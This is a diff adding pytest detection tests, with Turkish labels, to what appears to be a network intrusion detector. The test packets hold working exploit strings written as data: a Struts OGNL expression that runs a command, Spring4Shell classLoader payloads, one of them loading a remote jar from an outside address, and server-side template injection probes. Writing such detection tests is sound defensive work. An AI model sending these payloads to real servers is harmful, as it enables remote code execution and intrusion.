@@ -148,3 +148,52 @@ def test_ipv6():
     [finding] = _findings([_get(ATTEMPT, src="2001:db8::5", dst="2001:db8::80")])
 
     assert finding.source == "2001:db8::5"
+
+
+STRUTS, SPRING, SSTI = "Struts ifadesi (OGNL)", "Sınıf yükleyicisine erişim (Spring4Shell)", "Şablon enjeksiyonu (SSTI)"
+OGNL = "%{(#_='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(#cmd='id')}"
+SPRING_FIELD = "class.module.classLoader.resources.context.parent.pipeline.first.pattern"
+
+
+def _typed(content_type: str) -> PacketInfo:
+    return _packet(f"POST /a.action HTTP/1.1\r\nHost: a.test\r\nContent-Type: {content_type}\r\n\r\nx=1".encode())
+
+
+@pytest.mark.parametrize(("packet", "technique"), [
+    (_typed(OGNL), STRUTS),
+    (_get("/%25%7B%23a%3D1%7D/x.action"), STRUTS),
+    (_get("/x?redirect:%24%7B%23req%3D%23context.get('a')%7D"), STRUTS),
+    (_get("/x?n=%40org.apache.struts2.ServletActionContext%40getRequest()"), STRUTS),
+    (_post(f"{SPRING_FIELD}=%25%7Bc2%7Di"), SPRING),
+    (_get("/x?class.classLoader.URLs[0]=http://198.51.100.7/a.jar"), SPRING),
+    (_post("class%5Bmodule%5D.classLoader.x=1"), SPRING),
+    (_get("/ara?q=%7B%7B7*7%7D%7D"), SSTI),
+    (_get("/ara?q=%24%7B191*7%7D"), SSTI),
+    (_get("/ara?q=%3C%25%3D+7*7+%25%3E"), SSTI),
+    (_post('{"ad": "{{7*\'7\'}}"}'), SSTI),
+    (_get("/ara?q=%7B%7Bx.__class__.__mro__[1].__subclasses__()%7D%7D"), SSTI),
+])
+def test_framework_and_template_attacks(packet, technique):
+    [finding] = _findings([packet])
+
+    assert finding.evidence["attack_techniques"] == [technique]
+    assert finding.severity is ThreatSeverity.MEDIUM
+
+
+@pytest.mark.parametrize("packet", [
+    _typed("multipart/form-data; boundary=----WebKit{7MA4}"),
+    _typed('application/json; profile="{ornek}"'),
+    _get("/x?tpl=%7B%7Bfiyat*2%7D%7D&u=%24%7Bad%7D&v=%24%7B%23liste%7D"),
+    _get("/x?renk=%23a%3D1&css=%7Bwidth:7*7%7D"),
+    _get("/x?class=module&classLoader=evet&subclass.name=a"),
+    _get("/x?e=ali@java.lang.com&f=__init__.py&g=self.__class__.__name__"),
+    _post("mesaj=2*3 kac eder"),
+    _post("class=classLoader nedir"),
+])
+def test_ordinary_braces_and_names_are_silent(packet):
+    assert _findings([packet]) == []
+
+
+def test_template_example_in_a_long_article_is_only_low():
+    text = "Bu saldiriyi deneyen kisi once arama kutusuna su ifadeyi yazar ve sayfada kirk dokuz gorur {{7*7}}"
+    assert [f.severity for f in _findings([_post(f"yazi={text}")])] == [ThreatSeverity.LOW]
